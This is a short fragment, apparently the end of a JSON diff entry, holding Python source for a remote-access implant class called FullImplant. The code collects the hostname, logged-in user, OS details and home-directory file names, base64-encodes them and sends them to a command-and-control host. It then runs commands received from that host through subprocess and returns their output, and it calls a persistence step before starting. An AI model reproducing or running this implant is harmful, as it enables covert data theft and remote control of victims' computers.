socket.gethostname(),\n            'user': os.getlogin(),\n            'os': platform.platform(),\n            'files': os.listdir(os.path.expanduser('~'))[:20]\n        }\n        self.s.sendall(base64.b64encode(json.dumps(data).encode()))\n    def shell(self):\n        while True:\n            d = self.s.recv(4096).decode()\n            if not d or d.strip() == 'exit':\n                break\n            out = subprocess.getoutput(d)\n            self.s.sendall(out.encode())\n    def run(self):\n        self.connect()\n        self.persist()\n        self.recon()\n        self.shell()\nif __name__ == '__main__':\n    FullImplant(C2_HOST, C2_PORT).run()"
+  }
+]
